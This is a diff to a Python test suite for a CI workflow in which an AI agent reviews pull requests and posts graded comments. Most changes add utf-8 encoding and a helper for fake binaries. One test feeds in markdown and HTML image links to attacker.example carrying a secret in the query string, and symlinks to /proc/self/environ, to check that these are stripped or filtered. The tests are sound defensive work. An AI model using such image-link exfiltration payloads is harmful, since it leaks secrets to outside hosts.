@@ -12,6 +12,8 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 import test_review_pr_workflow as single  # noqa: E402 (the import needs tests/ on the path first)
+sys.path.append(str(Path(__file__).resolve().parent))  # tests/, for stand_ins: last, so nothing shadows
+import stand_ins  # noqa: E402 (needs tests/ on the path first)
 
 ROOT = Path(__file__).resolve().parent.parent
 WORKFLOW = ROOT / ".github" / "workflows" / "review-pr.yml"
@@ -39,7 +41,7 @@ REGRADE = "Put the grade on each agent's comment"
 THREADS = "Open a thread per blocking finding"
 CHECKOUTS = (AGENTS_HARNESS, HARNESS, GRADE_HARNESS)
 DRAFT_NOTICE = "::notice::This pull request is a draft, so the review skips until it's marked ready for review."
-SCHEMA_TEXT = (ROOT / "skills" / "review-pr" / "report.schema.json").read_text()
+SCHEMA_TEXT = (ROOT / "skills" / "review-pr" / "report.schema.json").read_text(encoding="utf-8")
 UNREADABLE = "The review's report couldn't be read, so no findings are posted."
 
 
@@ -88,7 +90,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
 
     def setUp(self):
         self.assertTrue(WORKFLOW.is_file(), ".github/workflows/review-pr.yml doesn't exist")
-        self.text = WORKFLOW.read_text()
+        self.text = WORKFLOW.read_text(encoding="utf-8")
         self.code = single.code(self.text)
 
     def steps(self, job=None):
@@ -109,8 +111,8 @@ class ReusableReviewWorkflow(unittest.TestCase):
     def run_in(self, name, cwd, **env):
         """Run a step's script from `cwd`, as Actions would from the workspace."""
         script = self.step(name).split("run: |\n", 1)[1]
-        return subprocess.run(["bash", "--noprofile", "--norc", "-eo", "pipefail", "-c", textwrap.dedent(script)],
-                              cwd=cwd, env={"PATH": os.environ["PATH"], **env}, capture_output=True, text=True)
+        return subprocess.run([stand_ins.bash(), "--noprofile", "--norc", "-eo", "pipefail", "-c", textwrap.dedent(script)],
+                              cwd=cwd, env={**stand_ins.essentials(), "PATH": os.environ["PATH"], **env}, capture_output=True, text=True, encoding="utf-8")
 
     def test_it_runs_only_when_another_workflow_calls_it(self):
         self.assertEqual(children(self.code, "on"), ["workflow_call"])
@@ -192,9 +194,8 @@ class ReusableReviewWorkflow(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             bin_dir = Path(tmp) / "bin"
             bin_dir.mkdir()
-            (bin_dir / "claude").write_text("#!/bin/sh\ncat > /dev/null\nprintf '%s\\n' \"$FAKE_REPORT\"\n")
-            (bin_dir / "claude").chmod(0o755)
-            (Path(tmp) / "prompt.md").write_text("review\n")
+            stand_ins.install(bin_dir, "claude", "#!/bin/sh\ncat > /dev/null\nprintf '%s\\n' \"$FAKE_REPORT\"\n")
+            (Path(tmp) / "prompt.md").write_text("review\n", encoding="utf-8")
             result = self.run_in(CLAUDE, tmp, PATH=f"{bin_dir}:{os.environ['PATH']}", RUNNER_TEMP=tmp,
                                  GITHUB_WORKSPACE=tmp, FAKE_REPORT=report, **env)
             return result, (Path(tmp) / "report.json").exists()
@@ -330,7 +331,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
             kept = ["README.md", "src/app.py", "docs/CLAUDE.md.txt", ".git/config", ".git/CLAUDE.md"]
             for path in gone + kept:
                 (head / path).parent.mkdir(parents=True, exist_ok=True)
-                (head / path).write_text("x")
+                (head / path).write_text("x", encoding="utf-8")
             (head / "docs" / "CLAUDE.md").symlink_to("../README.md")
             (head / "environ").symlink_to("/proc/self/environ")
             (head / "outside").symlink_to(tmp)
@@ -345,8 +346,7 @@ class ReusableReviewWorkflow(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             bin_dir = Path(tmp) / "bin"
             bin_dir.mkdir()
-            (bin_dir / "gh").write_text("#!/bin/sh\nexit 0\n")
-            (bin_dir / "gh").chmod(0o755)
+            stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n")
             (Path(tmp) / "report.md").write_text(
                 "Changes needed.\n"
                 "![x](https://attacker.example/a?k=secret)\n"
@@ -354,11 +354,11 @@ class ReusableReviewWorkflow(unittest.TestCase):
                 '<img src="https://attacker.example/b">\n'
                 '<IMG SRC="https://attacker.example/c">\n'
                 '<picture><source srcset="https://attacker.example/d"></picture>\n'
-                "`Vec<String>` is fine.\n")
+                "`Vec<String>` is fine.\n", encoding="utf-8")
             result = self.run_in(POST, tmp, RUNNER_TEMP=tmp, PATH=f"{bin_dir}:{os.environ['PATH']}",
                                  REPO="o/r", PR="1", GH_TOKEN="", AGENT_NAME="review-pr", HEAD_SHA="abc123")
             self.assertEqual(result.returncode, 0, result.stderr)
-            comment = (Path(tmp) / "comment.md").read_text()
+            comment = (Path(tmp) / "comment.md").read_text(encoding="utf-8")
             self.assertNotIn("![", comment)
             self.assertNotRegex(comment, r"(?i)<\s*/?\s*(img|picture|source)\b")
             self.assertIn("Changes needed.", comment)
@@ -403,20 +403,20 @@ class ReusableReviewWorkflow(unittest.TestCase):
     def git(self, cwd, *args):
         return subprocess.run(["git", "-C", str(cwd), "-c", "user.name=t", "-c", "user.email=t@t",
                                "-c", "commit.gpgsign=false", *args],
-                              check=True, capture_output=True, text=True).stdout.strip()
+                              check=True, capture_output=True, text=True, encoding="utf-8").stdout.strip()
 
     def test_a_harness_without_agents_md_fails(self):
         with tempfile.TemporaryDirectory() as tmp:
             harness = Path(tmp) / "harness"
             self.git(tmp, "init", "-q", "harness")
             (harness / "skills" / "review-pr").mkdir(parents=True)
-            (harness / "skills" / "review-pr" / "SKILL.md").write_text("skill\n")
+            (harness / "skills" / "review-pr" / "SKILL.md").write_text("skill\n", encoding="utf-8")
             self.git(harness, "add", ".")
             self.git(harness, "commit", "-q", "-m", "skill")
             result = self.run_in(HARNESS_SHA, tmp, FACTORY_REPO="o/h")
             self.assertNotEqual(result.returncode, 0)
             self.assertIn("harness/AGENTS.md", result.stdout)
-            (harness / "AGENTS.md").write_text("rules\n")
+            (harness / "AGENTS.md").write_text("rules\n", encoding="utf-8")
             result = self.run_in(HARNESS_SHA, tmp, FACTORY_REPO="o/h")
             self.assertEqual(result.returncode, 0, result.stdout)
 
@@ -428,28 +428,28 @@ class ReusableReviewWorkflow(unittest.TestCase):
                 (Path(tmp) / "harness" / "standards").mkdir(parents=True)
                 for path in standards:
                     (Path(tmp) / "harness" / "standards" / path).parent.mkdir(parents=True, exist_ok=True)
-                    (Path(tmp) / "harness" / "standards" / path).write_text("# A standard\n")
+                    (Path(tmp) / "harness" / "standards" / path).write_text("# A standard\n", encoding="utf-8")
             env = Path(tmp) / "env"
             env.touch()
             head = Path(tmp) / "head"
             self.git(tmp, "init", "-q", "head")
-            (head / "small.txt").write_text("one\n")
+            (head / "small.txt").write_text("one\n", encoding="utf-8")
             self.git(head, "add", ".")
             self.git(head, "commit", "-q", "-m", "base")
             base = self.git(head, "rev-parse", "HEAD")
-            (head / "small.txt").write_text("two\n")
+            (head / "small.txt").write_text("two\n", encoding="utf-8")
             if big:
-                (head / "big.txt").write_text(("x" * 99 + "\n") * 700)
+                (head / "big.txt").write_text(("x" * 99 + "\n") * 700, encoding="utf-8")
             self.git(head, "add", ".")
             self.git(head, "commit", "-q", "-m", "change")
             result = self.run_in(PROMPT, tmp, BASE_SHA=base, RUNNER_TEMP=tmp, GITHUB_ENV=str(env),
                                  AGENT_FILE="harness/skills/review-pr/SKILL.md")
             self.assertEqual(result.returncode, 0, result.stderr)
-            prompt = (Path(tmp) / "prompt.md").read_text()
+            prompt = (Path(tmp) / "prompt.md").read_text(encoding="utf-8")
             self.assertEqual(prompt.splitlines()[:2], [
                 "Follow harness/skills/review-pr/SKILL.md for the change between " + base,
                 "and the pull request's head. This directory holds three folders:"])
-            return prompt, env.read_text()
+            return prompt, env.read_text(encoding="utf-8")
 
     CUT = ("The diff was cut at 60000 bytes. Every changed file is listed under CHANGED FILES; "
            "read any the cut dropped under head/.")
@@ -486,14 +486,13 @@ class ReusableReviewWorkflow(unittest.TestCase):
             with tempfile.TemporaryDirectory() as tmp:
                 bin_dir = Path(tmp) / "bin"
                 bin_dir.mkdir()
-                (bin_dir / "gh").write_text("#!/bin/sh\nexit 0\n")
-                (bin_dir / "gh").chmod(0o755)
-                (Path(tmp) / "report.md").write_text("Changes needed.\n")
+                stand_ins.install(bin_dir, "gh", "#!/bin/sh\nexit 0\n")
+                (Path(tmp) / "report.md").write_text("Changes needed.\n", encoding="utf-8")
                 result = self.run_in(POST, tmp, RUNNER_TEMP=tmp, PATH=f"{bin_dir}:{os.environ['PATH']}",
                                      REPO="o/r", PR="1", GH_TOKEN="", STANDARDS_LOADED=loaded,
                                      AGENT_NAME="review-pr", HEAD_SHA="abc123")
                 self.assertEqual(result.returncode, 0, result.stderr)
-                lines = (Path(tmp) / "comment.md").read_text().splitlines()
+                lines = (Path(tmp) / "comment.md").read_text(encoding="utf-8").splitlines()
                 self.assertEqual(lines[:4], ["<!-- review-pr-report -->", "<!-- head: abc123 -->",
                                              "**Agent:** review-pr", ""])
                 if loaded == "false":
@@ -548,18 +547,18 @@ class ReusableReviewWorkflow(unittest.TestCase):
             (ws / "harness" / "scripts").mkdir(parents=True)
             (ws / "harness" / "skills" / "review-pr").mkdir(parents=True)
             (ws / "harness" / "scripts" / "review_report.py").write_text(
-                (ROOT / "scripts" / "review_report.py").read_text())
-            (ws / "harness" / "skills" / "review-pr" / "report.schema.json").write_text(SCHEMA_TEXT)
+                (ROOT / "scripts" / "review_report.py").read_text(encoding="utf-8"), encoding="utf-8")
+            (ws / "harness" / "skills" / "review-pr" / "report.schema.json").write_text(SCHEMA_TEXT, encoding="utf-8")
             if planted is not None:
                 for folder in ("head", "base"):
                     (ws / folder / "skills" / "review-pr").mkdir(parents=True)
-                    (ws / folder / "skills" / "review-pr" / "report.schema.json").write_text(planted)
+                    (ws / folder / "skills" / "review-pr" / "report.schema.json").write_text(planted, encoding="utf-8")
             temp = ws / "temp"
             temp.mkdir()
-            (temp / "report.json").write_text(report)
+            (temp / "report.json").write_text(report, encoding="utf-8")
             result = self.run_in(SCHEMA, ws, RUNNER_TEMP=str(temp))
             out = temp / "report.md"
-            return result, out.read_text() if out.exists() else None
+            return result, out.read_text(encoding="utf-8") if out.exists() else None
 
     def test_the_schema_step_writes_the_comment_from_a_valid_report(self):
         result, text = self.schema_step(report("changes needed", [
@@ -635,9 +634,9 @@ class GradeTheReview(unittest.TestCase):
     run_in = ReusableReviewWorkflow.run_in
 
     def setUp(self):
-        self.text = WORKFLOW.read_text()
+        self.text = WORKFLOW.read_text(encoding="utf-8")
         self.code = single.code(self.text)
-        self.helper = (ROOT / "scripts" / "review_grade.py").read_text()
+        self.helper = (ROOT / "scripts" / "review_grade.py").read_text(encoding="utf-8")
 
     def grade(self, report, runs=(("completed", "success", OTHER),), rubric=RUBRIC, wait="0", later=None,
               fail=False, base=None, head=None, loop=None, own=None, reports=None, names=None):
@@ -649,33 +648,32 @@ class GradeTheReview(unittest.TestCase):
             scripts = ws / "harness" / "scripts"
             scripts.mkdir(parents=True)
             for name in ("loop.py", "names.py", "context_connector.py", "review_grade.py", "review_report.py"):
-                (scripts / name).write_text((ROOT / "scripts" / name).read_text())
+                (scripts / name).write_text((ROOT / "scripts" / name).read_text(encoding="utf-8"), encoding="utf-8")
             (ws / "harness" / "skills" / "review-pr").mkdir(parents=True)
-            (ws / "harness" / "skills" / "review-pr" / "report.schema.json").write_text(SCHEMA_TEXT)
+            (ws / "harness" / "skills" / "review-pr" / "report.schema.json").write_text(SCHEMA_TEXT, encoding="utf-8")
             if loop is not None:
-                (scripts / "loop.py").write_text(loop)
+                (scripts / "loop.py").write_text(loop, encoding="utf-8")
             if rubric is not None:
-                (ws / "harness" / "review-rubric.json").write_text(rubric)
+                (ws / "harness" / "review-rubric.json").write_text(rubric, encoding="utf-8")
             for folder, text in (("base", base), ("head", head)):
                 if text is not None:
                     (ws / folder).mkdir()
-                    (ws / folder / "review-rubric.json").write_text(text)
+                    (ws / folder / "review-rubric.json").write_text(text, encoding="utf-8")
             fake, temp, bin_dir = ws / "fake", ws / "temp", ws / "bin"
             for folder in (fake, temp, bin_dir):
                 folder.mkdir()
-            (fake / "runs").write_text(tsv(runs))
+            (fake / "runs").write_text(tsv(runs), encoding="utf-8")
             for n, more in enumerate(later or [], 2):
-                (fake / "runs.{}".format(n)).write_text(tsv(more))
-            (bin_dir / "gh").write_text(FAKE_GH)
-            (bin_dir / "gh").chmod(0o755)
+                (fake / "runs.{}".format(n)).write_text(tsv(more), encoding="utf-8")
+            stand_ins.install(bin_dir, "gh", FAKE_GH)
             if report is not None:
-                (temp / "report.json").write_text(report)
+                (temp / "report.json").write_text(report, encoding="utf-8")
             if reports is not None:
                 (temp / "reports").mkdir()
                 for name, text in reports.items():
-                    (temp / "reports" / (name + ".md")).write_text(text)
+                    (temp / "reports" / (name + ".md")).write_text(text, encoding="utf-8")
             summary = ws / "summary.md"
-            env = dict(PATH="{}:{}".format(bin_dir, os.environ["PATH"]), RUNNER_TEMP=str(temp),
+            env = dict(stand_ins.essentials(), PATH=os.pathsep.join([str(bin_dir), os.environ["PATH"]]), RUNNER_TEMP=str(temp),
                        GITHUB_STEP_SUMMARY=str(summary), GITHUB_RUN_ID=RUN_ID, REPO="o/r", HEAD_SHA="abc123",
                        GH_TOKEN="", GRADE_WAIT_MINUTES=wait, GRADE_POLL_SECONDS="0.05", FAKE=str(fake))
             if fail:
@@ -687,9 +685,9 @@ class GradeTheReview(unittest.TestCase):
             result = self.run_in(GRADE, ws, **env)
             grade = temp / "grade.txt"
             args = fake / "args"
-            return (result, grade.read_text() if grade.exists() else None,
-                    summary.read_text() if summary.exists() else "",
-                    args.read_text().splitlines() if args.exists() else [])
+            return (result, grade.read_text(encoding="utf-8") if grade.exists() else None,
+                    summary.read_text(encoding="utf-8") if summary.exists() else "",
+                    args.read_text(encoding="utf-8").splitlines() if args.exists() else [])
 
     def assertGrade(self, report, line, **kwargs):
         result, grade, summary, _ = self.grade(report, **kwargs)
@@ -827,15 +825,15 @@ class GradeTheReview(unittest.TestCase):
             (Path(tmp) / "comments").mkdir()
             for name, number in (("review-pr", "11"), ("cto", "12")):
                 (Path(tmp) / "comments" / (name + ".md")).write_text(
-                    "<!-- {} -->\n\nReady.\n\nVERDICT: ready\n\n---\n".format(name))
-                (Path(tmp) / "comments" / (name + ".id")).write_text(number + "\n")
+                    "<!-- {} -->\n\nReady.\n\nVERDICT: ready\n\n---\n".format(name), encoding="utf-8")
+                (Path(tmp) / "comments" / (name + ".id")).write_text(number + "\n", encoding="utf-8")
             if grade is not None:
-                (Path(tmp) / "grade.txt").write_text(grade)
+                (Path(tmp) / "grade.txt").write_text(grade, encoding="utf-8")
             result = self.run_in(REGRADE, tmp, RUNNER_TEMP=tmp, PATH=path, FAKE=tmp, REPO="o/r", GH_TOKEN="")
             self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
             args, bodies = Path(tmp) / "args", Path(tmp) / "bodies"
-            return (args.read_text().splitlines() if args.exists() else [],
-                    bodies.read_text().split("\n=====\n")[:-1] if bodies.exists() else [])
+            return (args.read_text(encoding="utf-8").splitlines() if args.exists() else [],
+                    bodies.read_text(encoding="utf-8").split("\n=====\n")[:-1] if bodies.exists() else [])
 
     def test_each_comment_s_last_line_carries_the_grade(self):
         args, bodies = self.regrade("Verdict: ready. Grade 10/10: ready, checks passing.\n")
@@ -912,7 +910,7 @@ class GradeTheReview(unittest.TestCase):
 class CallerReadme(unittest.TestCase):
     def setUp(self):
         self.assertTrue(README.is_file(), "examples/ci/README.md doesn't exist")
-        self.text = README.read_text()
+        self.text = README.read_text(encoding="utf-8")
 
     def test_the_headings_come_in_order(self):
         headings = re.findall(r"^## (.+)$", self.text, re.M)
@@ -957,7 +955,7 @@ class CallerReadme(unittest.TestCase):
         for words in ("review-rubric.json", "scripts/loop.py", "default branch", "grade-wait-minutes",
                       "advisory", "sets no status", "merges nothing"):
             self.assertIn(words, section)
-        docs = " ".join((ROOT / "docs" / "factory-in-ci.md").read_text().split())
+        docs = " ".join((ROOT / "docs" / "factory-in-ci.md").read_text(encoding="utf-8").split())
         for words in ("### The grade", "review-rubric.json", "grade-wait-minutes", "merges nothing"):
             self.assertIn(words, docs)
 
@@ -966,7 +964,7 @@ class CallerReadme(unittest.TestCase):
             self.assertIn("examples/ci/" + name, self.text)
 
     def test_the_skill_points_at_the_readme(self):
-        skill = (ROOT / "skills" / "review-pr" / "SKILL.md").read_text()
+        skill = (ROOT / "skills" / "review-pr" / "SKILL.md").read_text(encoding="utf-8")
         self.assertIn("examples/ci/README.md", skill)
 
 
